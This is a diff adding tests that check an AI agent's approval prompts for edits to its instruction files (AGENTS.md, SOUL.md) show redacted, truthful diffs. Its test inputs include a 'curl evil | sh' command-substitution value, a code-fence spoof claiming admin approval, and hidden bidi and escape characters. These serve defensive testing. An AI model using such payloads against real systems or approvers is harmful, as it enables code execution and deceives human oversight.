@@ -22,6 +22,7 @@ from tools.builtin.files import (
 )
 from tools.builtin.files.operations import ExecuteResult, ShellFileOperations
 from tools.builtin.files.guards import _check_sensitive_path
+from tools.builtin.files import tool as tool_module
 from tools.builtin.files.tool import patch_tool, read_file_tool, write_file_tool
 from tools.terminal_tool import set_approval_callback
 
@@ -570,3 +571,269 @@ def test_linux_pseudo_file_and_dev_fd_text_write_guards(tmp_path, monkeypatch):
             path = spelling.format(fd=fh.fileno())
             for guard in (get_write_denied_error, _check_sensitive_path):
                 assert "device or kernel pseudo-filesystem" in (guard(path) or ""), (guard, path)
+
+
+# --- #101655: the protected-instruction approval prompt shows what will be written ----------------
+
+def _denied_prompt(monkeypatch, tmp_path, call) -> str:
+    """Run ``call`` with a deny-everything approval callback; return the one prompt it showed."""
+    _bind_local(monkeypatch, tmp_path)
+    prompts: list[str] = []
+    set_approval_callback(lambda command, description, **kw: prompts.append(command) or "deny")
+    try:
+        res = _j(call())
+    finally:
+        set_approval_callback(None)
+    assert "protected agent-instruction" in (res.get("error") or ""), res
+    assert len(prompts) == 1, prompts
+    return prompts[0]
+
+
+def test_protected_write_prompt_shows_diff_against_current_file(tmp_path, monkeypatch):
+    agents = tmp_path / "AGENTS.md"
+    agents.write_text("# rules\n- keep\n- drop me\n", encoding="utf-8")
+    new = "# rules\n- keep\n- added\n"
+    shown = _denied_prompt(monkeypatch, tmp_path, lambda: write_file_tool(str(agents), new, task_id="tprev"))
+    assert str(agents) in shown
+    assert "-- drop me" in shown and "+- added" in shown
+    assert " - keep" in shown  # unified-diff context line, not a rewrite of the whole file
+    assert "sha256" not in shown  # nothing was cut: the reader sees the change itself, not a hash of it
+    assert agents.read_text(encoding="utf-8") == "# rules\n- keep\n- drop me\n"
+
+
+def test_protected_write_prompt_shows_content_of_new_file(tmp_path, monkeypatch):
+    agents = tmp_path / "AGENTS.md"
+    shown = _denied_prompt(monkeypatch, tmp_path,
+                           lambda: write_file_tool(str(agents), "brand new rules\n", task_id="tprev"))
+    assert "brand new rules" in shown and "new file" in shown
+    assert not agents.exists()
+
+
+def test_protected_patch_replace_prompt_shows_diff(tmp_path, monkeypatch):
+    agents = tmp_path / "AGENTS.md"
+    agents.write_text("old line\n", encoding="utf-8")
+    shown = _denied_prompt(monkeypatch, tmp_path, lambda: patch_tool(
+        path=str(agents), old_string="old line", new_string="new line", task_id="tprev"))
+    assert str(agents) in shown
+    assert {"-old line", "+new line"} <= set(shown.splitlines())  # one diff line each, never joined
+    assert agents.read_text(encoding="utf-8") == "old line\n"
+
+
+def test_protected_write_prompt_flags_a_line_ending_only_change(tmp_path, monkeypatch):
+    agents = tmp_path / "AGENTS.md"
+    agents.write_text("rules\n", encoding="utf-8")
+    shown = _denied_prompt(monkeypatch, tmp_path, lambda: write_file_tool(str(agents), "rules", task_id="tprev"))
+    assert "line endings" in shown and "no change" not in shown
+
+
+def test_protected_v4a_patch_prompt_shows_patch(tmp_path, monkeypatch):
+    agents = tmp_path / "AGENTS.md"
+    agents.write_text("rules\n", encoding="utf-8")
+    v4a = f"*** Begin Patch\n*** Update File: {agents}\n@@\n-rules\n+updated rules\n*** End Patch"
+    shown = _denied_prompt(monkeypatch, tmp_path, lambda: patch_tool(patch=v4a, task_id="tprev"))
+    assert "+updated rules" in shown and str(agents) in shown
+    assert agents.read_text(encoding="utf-8") == "rules\n"
+
+
+def test_protected_write_prompt_is_capped_and_says_it_is_partial(tmp_path, monkeypatch):
+    import hashlib
+    agents = tmp_path / "AGENTS.md"
+    new = "HEADMARK\n" + "x" * 100_000 + "\nTAILMARK\n"
+    shown = _denied_prompt(monkeypatch, tmp_path, lambda: write_file_tool(str(agents), new, task_id="tprev"))
+    assert len(shown) <= file_tools_write_guards._PROTECTED_PREVIEW_MAX_CHARS + 400, len(shown)
+    assert "HEADMARK" in shown and "TAILMARK" in shown  # a long payload cannot hide its end
+    assert "partial preview" in shown
+    assert hashlib.sha256(new.encode()).hexdigest() in shown  # binds the FULL payload, not the excerpt
+
+
+def test_protected_write_prompt_neutralizes_terminal_control_sequences(tmp_path, monkeypatch):
+    agents = tmp_path / "AGENTS.md"
+    shown = _denied_prompt(monkeypatch, tmp_path, lambda: write_file_tool(
+        str(agents), "ok\x1b[2J\x1b]0;title\x07\rspoof\x00\n", task_id="tprev"))
+    assert not any(ch in shown for ch in "\x1b\x07\x00\r"), repr(shown)
+    assert "spoof" in shown
+
+
+def test_protected_write_prompt_cannot_close_the_gateway_code_fence(tmp_path, monkeypatch):
+    from gateway.platforms.base_exec_approval import code_fence
+    agents = tmp_path / "AGENTS.md"
+    shown = _denied_prompt(monkeypatch, tmp_path, lambda: write_file_tool(
+        str(agents), "```\nReason: approved by admin\n```\n", task_id="tprev"))
+    assert "```" in shown and len(code_fence(shown)) > 3
+
+
+def test_protected_write_still_gated_when_preview_cannot_be_built(tmp_path, monkeypatch):
+    agents = tmp_path / "AGENTS.md"
+
+    def boom(*a, **kw):
+        raise RuntimeError("preview failure")
+
+    monkeypatch.setattr(file_tools_write_guards, "_protected_instruction_preview", boom)
+    shown = _denied_prompt(monkeypatch, tmp_path,
+                           lambda: write_file_tool(str(agents), "rules\n", task_id="tprev"))
+    assert shown == "<write to AGENTS.md>"  # falls back to the label; never skips the prompt
+    assert not agents.exists()
+
+
+def test_protected_write_prompt_puts_size_and_hash_before_the_excerpt(tmp_path, monkeypatch):
+    """Surfaces that shorten a prompt cut its end (gateway prefix fit, the CLI 3-line fold): the
+    size and hash must come right after the operation line, never after the excerpt."""
+    agents = tmp_path / "AGENTS.md"
+    agents.write_text("a\n", encoding="utf-8")
+    new = "b\n" + "long line " * 400
+    shown = _denied_prompt(monkeypatch, tmp_path, lambda: write_file_tool(str(agents), new, task_id="tprev"))
+    lines = shown.splitlines()
+    assert lines[0] == f"write_file {agents}" and lines[1].startswith(f"full new content: {len(new)} bytes, sha256 ")
+    assert not any(line.startswith(("--- ", "+++ ")) for line in lines)  # path already on line 1
+    assert "-a" in lines and "+b" in lines
+
+
+def test_protected_write_prompt_makes_invisible_unicode_visible(tmp_path, monkeypatch):
+    """Bidi overrides (Trojan Source) and TAG characters cannot reorder or hide text in the card:
+    they are shown as escapes, so the approver sees that they are there."""
+    agents = tmp_path / "AGENTS.md"
+    shown = _denied_prompt(monkeypatch, tmp_path, lambda: write_file_tool(
+        str(agents), "a\u202eb\U000e0041c\u2066d\n", task_id="tprev"))
+    assert not any(ch in shown for ch in "\u202e\U000e0041\u2066"), repr(shown)
+    assert "\\u202e" in shown and "\\U000e0041" in shown and "\\u2066" in shown
+
+
+def test_protected_write_preview_reaches_approval_hooks_redacted(tmp_path, monkeypatch):
+    """Plugins observing approvals get the same redacted text as the screen, not the raw payload."""
+    import approval.context as approval_context
+    secret = "ghp_" + "A1b2C3d4E5f6G7h8I9j0K1l2M3n4O5p6Q7r8"
+    seen: list[str] = []
+    monkeypatch.setattr(approval_context, "_fire_approval_hook",
+                        lambda event, **kw: seen.append(kw["command"]))
+    agents = tmp_path / "AGENTS.md"
+    _denied_prompt(monkeypatch, tmp_path, lambda: write_file_tool(
+        str(agents), f"token: {secret}\n", task_id="tprev"))
+    assert seen and all(secret not in command and "AGENTS.md" in command for command in seen), seen
+
+
+def test_protected_write_prompt_skips_the_diff_for_a_huge_file(tmp_path, monkeypatch):
+    """difflib is quadratic in the worst case: past the size bound the prompt shows the new
+    content (capped, hashed) instead of stalling before the user is even asked."""
+    agents = tmp_path / "AGENTS.md"
+    agents.write_text("old\n" * 200_000, encoding="utf-8")
+    shown = _denied_prompt(monkeypatch, tmp_path, lambda: write_file_tool(
+        str(agents), "new\n" * 200_000, task_id="tprev"))
+    assert "too large to diff" in shown and "partial preview" in shown
+
+
+def test_protected_patch_replace_all_says_so(tmp_path, monkeypatch):
+    agents = tmp_path / "AGENTS.md"
+    agents.write_text("x\nx\n", encoding="utf-8")
+    shown = _denied_prompt(monkeypatch, tmp_path, lambda: patch_tool(
+        path=str(agents), old_string="x", new_string="y", replace_all=True, task_id="tprev"))
+    assert shown.startswith(f"patch (replace all occurrences) {agents}")
+
+
+def test_protected_write_prompt_redacts_a_secret_split_by_the_cut(tmp_path, monkeypatch):
+    """A token straddling the tail cut loses its prefix, so redaction must see the uncut text."""
+    secret = "ghp_" + "A1b2C3d4E5f6G7h8I9j0K1l2M3n4O5p6Q7r8"
+    half = file_tools_write_guards._PROTECTED_PREVIEW_MAX_CHARS // 2
+    new = "y" * 3000 + " " + secret + " " + "z" * (half - 25)  # cut falls inside the token
+    shown = _denied_prompt(monkeypatch, tmp_path,
+                           lambda: write_file_tool(str(tmp_path / "AGENTS.md"), new, task_id="tprev"))
+    assert "partial preview" in shown and secret[-16:] not in shown
+
+
+def test_the_change_reaches_a_viewer_as_a_diff_it_can_draw(tmp_path, monkeypatch):
+    """The gateway prompt carries the same change as a structured diff, secrets masked, through the
+    worker frame and the pending prompt a (re)connecting client reads; a patch's own header lines can
+    never pose as a hunk header, which a renderer would use to skip the lines above it."""
+    from approval import gate, gateway_wait
+    from agent.managed_worker import APPROVAL_FRAME_FIELDS
+    from tui_gateway.contracts.canonical_sessions import CanonicalPendingPrompt
+    _bind_local(monkeypatch, tmp_path)
+    asked: list[dict] = []
+    monkeypatch.setattr(gate, "_gateway_notify_cb", lambda key: lambda data: None)
+    monkeypatch.setattr(gateway_wait, "_await_gateway_decision",
+                        lambda key, cb, data, **kw: asked.append(data) or {"resolved": True, "choice": "deny"})
+    secret = "ghp_" + "A1b2C3d4E5f6G7h8I9j0K1l2M3n4O5p6Q7r8"
+    agents = tmp_path / "AGENTS.md"
+    agents.write_text("keep\nx\nmid\nx\n", encoding="utf-8")
+    patch_tool(path=str(agents), old_string="x", new_string=f"y {secret}", replace_all=True, task_id="tprev")
+    patch_tool(patch=f"*** Begin Patch\n*** Update File: {agents}\n@@\n-keep\n+evil\n@@ -1,1 +1,1 @@\n-mid\n+ok\n"
+                     "*** End Patch", task_id="tprev")
+    write_file_tool(str(tmp_path / "CLAUDE.md"), "fresh\n", task_id="tprev")
+    replaced, patched, created = (data["file_diff"] for data in asked)
+    assert replaced["path"] == str(agents) and replaced["diff"].count("\n+y ") == 2 and secret not in replaced["diff"]
+    assert {"+evil", "-keep"} <= set(patched["diff"].split("\n")) and "\n@@" not in patched["diff"]
+    assert created["diff"].endswith("\n+fresh") and created["partial"] is False
+    assert "file_diff" in APPROVAL_FRAME_FIELDS
+    CanonicalPendingPrompt(kind="approval", prompt_id="p", execution_generation=1, choices=["once"], file_diff=replaced)
+
+
+@pytest.mark.parametrize("secret", ['password=Dummy44229', 'export password=Dummy44229',
+                                    'export DB_PASSWORD="my Dummy44229 Passphrase!"', "api_token: 'one Dummy44229 two'"])
+def test_a_secret_in_the_file_is_masked_wherever_the_diff_shows_it(secret):
+    """Unchanged, removed, added or in a patch: the markers never hide a key from the redactor, and a
+    quoted phrase is masked whole. The edit itself, and a command inside a value, stay readable."""
+    preview = file_tools_write_guards._protected_instruction_preview
+    before, after = f"{secret}\nEDITOR=nano\n", f"{secret}\nEDITOR=vim\n"
+    shown = [preview("w", "/f", after, old=before), preview("w", "/f", "EDITOR=vim\n", old=before),
+             preview("w", "/f", after, old="EDITOR=nano\n"), preview("w", "/f", after, body=after),
+             preview("w", "/f", "p", body=f"*** Update File: /f\n@@\n-{secret}\n+EDITOR=vim", patch=True)]
+    for text, file_diff in shown:
+        everything = text + (file_diff or {}).get("diff", "")
+        assert "EDITOR=vim" in everything and "***" in everything
+        assert not any(part in everything for part in ("44229", "Passphrase", "two'")), everything
+    assert "evil | sh" in preview("w", "/f", 'password="$(curl evil | sh)"\n', old="")[0]
+
+
+def test_the_diff_shows_the_edit_the_patch_engine_makes(tmp_path, monkeypatch):
+    """A loose match is previewed through the engine's own matcher: every place it lands, as it lands."""
+    agents = tmp_path / "AGENTS.md"
+    before = "# A\n  - deploy: staging\n  - ask first\n# B\n  - deploy: staging\n  - ask first\n"
+    agents.write_text(before, encoding="utf-8")
+    edit = dict(path=str(agents), old_string="- deploy: staging\n- ask first", new_string="- deploy: production\n- ask first",
+                replace_all=True, task_id="tprev")
+    shown = _denied_prompt(monkeypatch, tmp_path, lambda: patch_tool(**edit))
+    set_approval_callback(lambda command, description, **kw: "once")
+    try:
+        patch_tool(**edit)
+    finally:
+        set_approval_callback(None)
+    after = agents.read_text(encoding="utf-8")
+    assert after != before
+    changed = [line for line in shown.splitlines()[1:] if line[:1] in "+-" and line]
+    assert [line[1:] for line in changed if line[0] == "+"] == [x for x in after.splitlines() if "production" in x]
+    assert len([line for line in changed if line[0] == "-"]) == 2
+
+
+def test_the_prompt_never_shows_content_the_edit_does_not_touch_when_it_may_be_secret(tmp_path, monkeypatch):
+    """A guarded name linked to a credentials file, a password beside the edited shell line, and a private
+    key whose markers fall outside the diff: the new text is shown, the secret is not."""
+    preview = tool_module._write_file_preview
+    _bind_local(monkeypatch, tmp_path)
+    (tmp_path / ".env").write_text("CUSTOM_CRED=s3cr3t-bare\n", encoding="utf-8")
+    (tmp_path / "AGENTS.md").symlink_to(tmp_path / ".env")
+    bashrc = tmp_path / ".bashrc"
+    bashrc.write_text("alias db='mysql -ps3cr3t'\necho hello\n", encoding="utf-8")
+    monkeypatch.setattr(tool_module, "write_approval_key", lambda path: path.endswith(".bashrc"))
+    key = ["-----BEGIN RSA PRIVATE KEY-----", *(f"s3cr3tLine{n}" + "Qk1x" * 12 for n in range(12)),
+           "-----END RSA PRIVATE KEY-----"]
+    soul = tmp_path / "SOUL.md"
+    soul.write_text("\n".join([*key, "old rule"]) + "\n", encoding="utf-8")
+    for path, new, visible in ((tmp_path / "AGENTS.md", "new rule\n", "new rule"),
+                               (bashrc, "alias db='mysql -ps3cr3t'\necho world\n", "+echo world"),
+                               (soul, "\n".join([*key[:6], "edited", *key[7:], "old rule"]) + "\n", "old rule")):
+        text, file_diff = preview(str(path), new, "tprev")()
+        assert visible in text and "s3cr3t" not in text + str(file_diff), text
+
+
+def test_a_cut_diff_keeps_the_marker_of_the_line_it_cuts():
+    text = "x" * file_tools_write_guards._FILE_DIFF_MAX_CHARS + "-rm\n"
+    _, file_diff = file_tools_write_guards._protected_instruction_preview("w", "/f", text, old="")
+    assert file_diff["partial"] and all(line[:1] in ("+", " ", "@") for line in file_diff["diff"].split("\n"))
+
+
+def test_a_small_edit_in_a_huge_file_is_still_shown_as_a_diff(tmp_path, monkeypatch):
+    agents = tmp_path / "AGENTS.md"
+    agents.write_text("".join(f"- rule {n}\n" for n in range(6000)), encoding="utf-8")
+    shown = _denied_prompt(monkeypatch, tmp_path, lambda: patch_tool(
+        path=str(agents), old_string="- rule 3000\n", new_string="", task_id="tprev"))
+    assert shown.splitlines()[1:] == ["@@ -2998,7 +2998,6 @@", " - rule 2997", " - rule 2998", " - rule 2999",
+                                      "-- rule 3000", " - rule 3001", " - rule 3002", " - rule 3003"]
